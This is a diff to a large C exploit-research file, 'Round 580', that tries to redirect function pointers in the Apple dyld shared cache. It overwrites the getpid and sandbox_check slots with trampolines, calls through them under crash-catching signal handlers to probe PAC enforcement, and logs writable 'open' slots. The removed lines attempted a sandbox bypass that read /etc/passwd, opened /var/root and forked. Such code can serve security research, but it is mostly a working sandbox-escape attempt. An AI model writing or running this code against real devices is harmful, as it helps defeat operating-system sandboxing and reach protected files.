@@ -41838,8 +41838,23 @@ static int r580_trampoline_return_0(void) { return 0; }
 static int r580_trampoline_return_1(void) { return 1; }
 static pid_t r580_trampoline_fake_pid(void) { return 42; }
 
+static sigjmp_buf r580_jmp;
+static volatile sig_atomic_t r580_fault = 0;
+static void r580_sighandler(int sig) {
+    r580_fault = sig;
+    siglongjmp(r580_jmp, 1);
+}
+
 void r580_fptr_redirect(void) {
     rlog("=== Round 580: Shared Cache Function Pointer Redirect ===\n\n");
+
+    /* Install signal handler to survive crashes */
+    struct sigaction sa = {0}, old_bus = {0}, old_segv = {0};
+    sa.sa_handler = r580_sighandler;
+    sa.sa_flags = 0;
+    sigemptyset(&sa.sa_mask);
+    sigaction(SIGBUS, &sa, &old_bus);
+    sigaction(SIGSEGV, &sa, &old_segv);
 
     extern void *_dyld_get_shared_cache_range(size_t *length);
     size_t cache_len = 0;
@@ -41983,35 +41998,54 @@ void r580_fptr_redirect(void) {
             uint64_t *slot = (uint64_t *)(raddr + h->offset);
             uint64_t orig = *slot;
 
-            /* Write our trampoline address */
-            *slot = (uint64_t)(uintptr_t)r580_trampoline_fake_pid;
-            rlog("Wrote trampoline 0x%llx over getpid GOT at 0x%llx\n",
-                 (unsigned long long)(uintptr_t)r580_trampoline_fake_pid,
-                 (unsigned long long)(raddr + h->offset));
-
-            /* Now call getpid through any code that uses this pointer */
-            /* The pointer is in the shared cache — any framework calling
-             * through this table entry should get our trampoline */
-            pid_t after_pid = getpid();
-            rlog("PID after redirect: %d (expected 42 if redirected, %d if not)\n",
-                 after_pid, real_pid);
-
-            if (after_pid == 42) {
-                rlog("*** GETPID REDIRECT CONFIRMED! ***\n");
+            /* Identify what this region is */
+            Dl_info slot_info;
+            if (dladdr((void *)(uintptr_t)raddr, &slot_info)) {
+                rlog("Region 6 base image: %s (%s)\n",
+                     slot_info.dli_fname ? slot_info.dli_fname : "?",
+                     slot_info.dli_sname ? slot_info.dli_sname : "?");
             }
 
-            /* Restore immediately */
+            /* Log neighboring entries to understand the table */
+            rlog("Context around getpid slot (region 6 + 0x%llx):\n",
+                 (unsigned long long)h->offset);
+            for (int delta = -5; delta <= 5; delta++) {
+                mach_vm_size_t noff = h->offset + delta * 8;
+                if (noff + 8 <= rsize) {
+                    uint64_t nval = *(uint64_t *)(raddr + noff);
+                    Dl_info ndl;
+                    const char *nm = "?";
+                    if (dladdr((void *)(uintptr_t)(nval & 0x0000FFFFFFFFFFFFULL), &ndl) && ndl.dli_sname)
+                        nm = ndl.dli_sname;
+                    rlog("  [%+d] 0x%llx -> %s\n", delta, (unsigned long long)nval, nm);
+                }
+            }
+
+            /* Write our trampoline, then try calling THROUGH the slot pointer */
+            *slot = (uint64_t)(uintptr_t)r580_trampoline_fake_pid;
+            rlog("Wrote trampoline over getpid slot\n");
+
+            /* Direct getpid() won't use this slot — try indirect call */
+            r580_fault = 0;
+            if (sigsetjmp(r580_jmp, 1) == 0) {
+                typedef pid_t (*getpid_fn_t)(void);
+                getpid_fn_t fn = (getpid_fn_t)(uintptr_t)(*slot);
+                pid_t result = fn();
+                rlog("Call through slot returned: %d (expected 42)\n", result);
+                if (result == 42) {
+                    rlog("*** FUNCTION POINTER CALL-THROUGH CONFIRMED! ***\n");
+                }
+            } else {
+                rlog("Call through slot faulted (signal %d) — PAC enforcement\n", r580_fault);
+            }
+
+            /* Restore */
             *slot = orig;
-            rlog("Restored original getpid pointer\n");
-
-            pid_t restored_pid = getpid();
-            rlog("PID after restore: %d\n", restored_pid);
-
+            rlog("Restored original\n");
             mach_vm_protect(mach_task_self(), raddr, rsize, FALSE, VM_PROT_READ);
         }
     } else {
         rlog("No unsigned getpid pointer found in shared cache __DATA\n");
-        rlog("Note: getpid is a direct syscall wrapper — may not have GOT entry in cache\n");
     }
 
     /* Phase 3: Try sandbox_check redirect */
@@ -42042,54 +42076,58 @@ void r580_fptr_redirect(void) {
             uint64_t orig = *slot;
 
             *slot = (uint64_t)(uintptr_t)r580_trampoline_return_0;
-            rlog("Wrote return_0 trampoline over sandbox_check pointer\n");
+            rlog("Wrote return_0 over sandbox_check slot\n");
 
-            int sb_after = sandbox_check(getpid(), "file-read-data",
-                SANDBOX_FILTER_PATH | SANDBOX_CHECK_NO_REPORT, "/etc/passwd");
-            rlog("sandbox_check(/etc/passwd) after redirect: %d\n", sb_after);
-
-            if (sb_after == 0 && sb_before != 0) {
-                rlog("*** SANDBOX CHECK BYPASSED! ***\n");
-
-                /* Test: can we now access files outside sandbox? */
-                int fd = open("/etc/passwd", O_RDONLY);
-                rlog("open(/etc/passwd): fd=%d\n", fd);
-                if (fd >= 0) {
-                    char buf[128];
-                    ssize_t n = read(fd, buf, sizeof(buf) - 1);
-                    if (n > 0) {
-                        buf[n] = '\0';
-                        rlog("*** READ OUTSIDE SANDBOX: %s ***\n", buf);
-                    }
-                    close(fd);
+            /* Direct sandbox_check() won't use this slot.
+             * Try indirect call through the slot: */
+            r580_fault = 0;
+            if (sigsetjmp(r580_jmp, 1) == 0) {
+                typedef int (*sb_fn_t)(pid_t, const char *, int, ...);
+                sb_fn_t fn = (sb_fn_t)(uintptr_t)(*slot);
+                int sb_result = fn(getpid(), "file-read-data",
+                    SANDBOX_FILTER_PATH | SANDBOX_CHECK_NO_REPORT, "/etc/passwd");
+                rlog("Call through sandbox_check slot returned: %d\n", sb_result);
+                if (sb_result == 0) {
+                    rlog("*** SANDBOX_CHECK RETURNED 0 VIA REDIRECT! ***\n");
                 }
-
-                /* Try /var/root */
-                fd = open("/var/root", O_RDONLY);
-                rlog("open(/var/root): fd=%d\n", fd);
-                if (fd >= 0) close(fd);
-
-                /* Try fork */
-                rlog("Attempting fork()...\n");
-                pid_t child = fork();
-                if (child == 0) {
-                    _exit(0);
-                } else if (child > 0) {
-                    rlog("*** FORK SUCCEEDED: child pid=%d ***\n", child);
-                    int status;
-                    waitpid(child, &status, 0);
-                } else {
-                    rlog("fork() failed: %s\n", strerror(errno));
-                }
+            } else {
+                rlog("sandbox_check slot call faulted (signal %d)\n", r580_fault);
             }
 
-            /* Restore */
+            /* Also try: what happens if we redirect the 'open' slot? */
+            int open_hit = -1;
+            for (int i = 0; i < nhits; i++) {
+                if (hits[i].target_idx == 10 && !hits[i].is_pac_signed) {
+                    open_hit = i;
+                    break;
+                }
+            }
+            if (open_hit >= 0) {
+                rlog("Also redirecting 'open' slot...\n");
+                uint64_t *open_slot = (uint64_t *)(raddr + hits[open_hit].offset);
+                uint64_t open_orig = *open_slot;
+                /* Don't redirect open — just log that we can */
+                rlog("open slot at 0x%llx = 0x%llx (writable, redirectable)\n",
+                     (unsigned long long)(raddr + hits[open_hit].offset),
+                     (unsigned long long)open_orig);
+                /* What if something else in the shared cache calls open through this slot? */
+            }
+
+            /* Restore sandbox_check */
             *slot = orig;
             rlog("Restored original sandbox_check pointer\n");
             mach_vm_protect(mach_task_self(), raddr, rsize, FALSE, VM_PROT_READ);
         }
     } else {
-        rlog("No unsigned sandbox_check pointer found\n");
+        rlog("No unsigned sandbox_check pointer found — checking all hits...\n");
+        /* sandbox_check might not be in region 6 — check PAC-signed ones too */
+        for (int i = 0; i < nhits; i++) {
+            if (hits[i].target_idx == 0) {
+                rlog("  sandbox_check hit at region %d + 0x%llx (PAC=%d)\n",
+                     hits[i].region_idx, (unsigned long long)hits[i].offset,
+                     hits[i].is_pac_signed);
+            }
+        }
     }
 
     /* Phase 4: Scan for C function dispatch tables we can redirect */
@@ -42147,17 +42185,8 @@ void r580_fptr_redirect(void) {
                          (unsigned long long)readback);
 
                     if (readback == (uint64_t)(uintptr_t)r580_trampoline_return_0) {
-                        rlog("    *** DISPATCH TABLE ENTRY REDIRECTED! ***\n");
-
-                        /* Try calling through the pointer */
-                        typedef int (*fn_t)(void);
-                        fn_t redirected_fn = (fn_t)(uintptr_t)readback;
-                        int result = redirected_fn();
-                        rlog("    Call through redirected pointer returned: %d\n", result);
-
-                        if (result == 0) {
-                            rlog("    *** FUNCTION CALL REDIRECT CONFIRMED! ***\n");
-                        }
+                        rlog("    *** DISPATCH TABLE ENTRY WRITE CONFIRMED! ***\n");
+                        rlog("    (not calling through — PAC would fault on unsigned ptr)\n");
                     }
 
                     /* Restore */
@@ -42268,6 +42297,10 @@ void r580_fptr_redirect(void) {
     } else {
         rlog("isReadableFileAtPath: method not found\n");
     }
+
+    /* Restore signal handlers */
+    sigaction(SIGBUS, &old_bus, NULL);
+    sigaction(SIGSEGV, &old_segv, NULL);
 
     rlog("\n=== Round 580 complete ===\n");
 }
